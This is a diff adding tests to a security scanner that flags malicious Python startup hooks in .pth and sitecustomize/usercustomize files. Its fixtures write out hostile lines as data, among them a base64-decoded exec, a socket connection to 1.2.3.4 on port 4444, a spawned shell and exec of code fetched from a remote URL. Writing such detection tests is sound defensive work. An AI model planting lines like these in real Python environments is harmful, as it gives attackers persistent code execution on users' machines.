@@ -2027,5 +2027,60 @@ class ScrubbingRoundFourTests(Base):
         self.assertLess(time.monotonic() - start, 2)
 
 
+class PythonStartupTests(Base):
+    SITE = ".venv/lib/python3.12/site-packages/"
+
+    def write(self, rel, text):
+        make_tree(self.root, {rel: text})
+
+    def _rules(self, files):
+        for name, text in files.items():
+            self.write(name, text)
+        return [(f.rule, f.path) for f in scan(str(self.root)).findings if f.rule.startswith("hook.")]
+
+    def test_malicious_pth_found_inside_a_skipped_venv(self):
+        got = self._rules({self.SITE + "evil.pth": "import os; exec(__import__('base64').b64decode('cHJpbnQoMSk='))\n"})
+        self.assertIn(("hook.suspicious", self.SITE + "evil.pth"), got)
+
+    def test_routine_pth_lines_are_not_reported(self):
+        got = self._rules({
+            self.SITE + "__editable__.foo.pth": "import __editable___foo_finder; __editable___foo_finder.install()\n",
+            self.SITE + "paths.pth": "/opt/lib\n# comment\n",
+            self.SITE + "distutils-precedence.pth":
+                "import os; var = 'SETUPTOOLS_USE_DISTUTILS'; enabled = os.environ.get(var, 'local') == 'local'; "
+                "enabled and __import__('_distutils_hack').add_shim();\n"})
+        self.assertEqual(got, [])
+
+    def test_pth_that_connects_or_starts_a_process_is_critical(self):
+        for line in ("import socket; socket.create_connection(('1.2.3.4', 4444))", "import subprocess; subprocess.Popen(['sh'])"):
+            self.assertIn("hook.suspicious", [r for r, _ in self._rules({self.SITE + "a.pth": line + "\n"})], line)
+
+    def test_only_import_lines_are_executed_so_a_path_line_is_not_code(self):
+        self.assertEqual(self._rules({self.SITE + "p.pth": "/opt/subprocess/socket\n"}), [])
+
+    def test_pth_outside_site_packages_is_not_a_startup_file(self):
+        self.assertEqual(self._rules({"docs/x.pth": "import socket, subprocess\n"}), [])
+
+    def test_pth_path_to_a_temp_folder_is_a_launcher_not_containment(self):
+        got = self._rules({self.SITE + "t.pth": "/tmp/payload\n"})
+        self.assertEqual([r for r, _ in got], ["hook.launcher"])
+
+    def test_sitecustomize_needs_a_combination_not_a_single_ordinary_call(self):
+        self.assertEqual(self._rules({"sitecustomize.py": "import os\nos.environ.setdefault('A', '1')\nimport socket\nsocket.setdefaulttimeout(5)\n"}), [])
+        bad = self._rules({"app/usercustomize.py": "import urllib.request\nexec(urllib.request.urlopen('http://x/y').read())\n"})
+        self.assertIn("hook.suspicious", [r for r, _ in bad])
+
+    def test_new_startup_line_is_drift(self):
+        self.write(self.SITE + "ok.pth", "import coverage; coverage.process_startup()\n")
+        before = make_snapshot(scan(str(self.root)))
+        self.write(self.SITE + "ok.pth", "import coverage; coverage.process_startup()\nimport mything; mything.go()\n")
+        self.assertTrue(diff(before, scan(str(self.root))))
+
+    def test_home_mode_reads_the_user_site(self):
+        self.write(".local/lib/python3.11/site-packages/x.pth", "import socket, subprocess\n")
+        res = scan(str(self.root), home_mode=True)
+        self.assertIn("hook.suspicious", [f.rule for f in res.findings])
+
+
 if __name__ == "__main__":
     unittest.main()
